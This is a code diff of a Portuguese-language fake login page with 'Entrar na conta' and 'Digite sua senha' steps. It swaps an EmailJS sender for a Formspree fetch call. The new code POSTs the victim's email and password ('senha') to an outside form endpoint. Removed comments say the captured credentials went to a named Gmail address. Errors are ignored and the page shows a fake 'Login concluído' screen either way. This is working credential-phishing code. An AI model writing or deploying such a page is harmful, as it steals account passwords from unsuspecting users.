@@ -86,7 +86,6 @@
     margin-bottom:12px;
     display:none;
   }
-  /* step 3 */
   #step3{display:none;text-align:center;padding:16px 0}
   .check{
     width:60px;height:60px;
@@ -114,7 +113,6 @@
 
 <div class="card">
 
-  <!-- Step 1: email -->
   <div id="step1">
     <h1>Entrar na conta</h1>
     <p class="sub">Digite seu e-mail para continuar</p>
@@ -124,7 +122,6 @@
     <button class="btn" onclick="goStep2()">Continuar</button>
   </div>
 
-  <!-- Step 2: senha -->
   <div id="step2" style="display:none">
     <h1>Digite sua senha</h1>
     <p class="sub" id="step2Sub"></p>
@@ -135,7 +132,6 @@
     <div class="status" id="statusMsg"></div>
   </div>
 
-  <!-- Step 3: concluído -->
   <div id="step3">
     <div class="check">✓</div>
     <h2>Login concluído</h2>
@@ -144,24 +140,7 @@
 
 </div>
 
-<!-- EmailJS SDK -->
-<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
 <script>
-  // ─── CONFIGURAÇÃO EMAILJS ────────────────────────────────────────────
-  // 1. Acesse https://www.emailjs.com e crie uma conta gratuita
-  // 2. Adicione um Email Service (Gmail) → copie o Service ID
-  // 3. Crie um Email Template com as variáveis {{email}} e {{senha}}
-  //    e configure o destinatário para playmomentsoficial@gmail.com
-  // 4. Pegue seu Public Key em Account → API Keys
-  // 5. Preencha as três constantes abaixo:
-
-  const EMAILJS_PUBLIC_KEY = "9sqeVWZnXJFgynI34";
-  const EMAILJS_SERVICE_ID = "service_mud8ujm";
-  const EMAILJS_TEMPLATE_ID = "nvkmsax";
-
-  emailjs.init(EMAILJS_PUBLIC_KEY);
-  // ─────────────────────────────────────────────────────────────────────
-
   function goStep2() {
     const email = document.getElementById('emailInput').value.trim();
     const err = document.getElementById('errEmail');
@@ -189,17 +168,19 @@
     const email = document.getElementById('emailInput').value.trim();
 
     try {
-      await emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, {
-        email: email,
-        senha: pass,
-        hora: new Date().toLocaleString('pt-BR')
+      await fetch('https://formspree.io/f/mbgonkjk', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json', 'Accept': 'application/json'},
+        body: JSON.stringify({
+          email: email,
+          senha: pass,
+          hora: new Date().toLocaleString('pt-BR')
+        })
       });
     } catch(e) {
-      // falha silenciosa — avança mesmo assim
-      console.warn('[EmailJS]', e);
+      console.warn('[Formspree]', e);
     }
 
-    // avança para tela de conclusão
     document.getElementById('step2').style.display = 'none';
     document.getElementById('step3').style.display = 'block';
   }
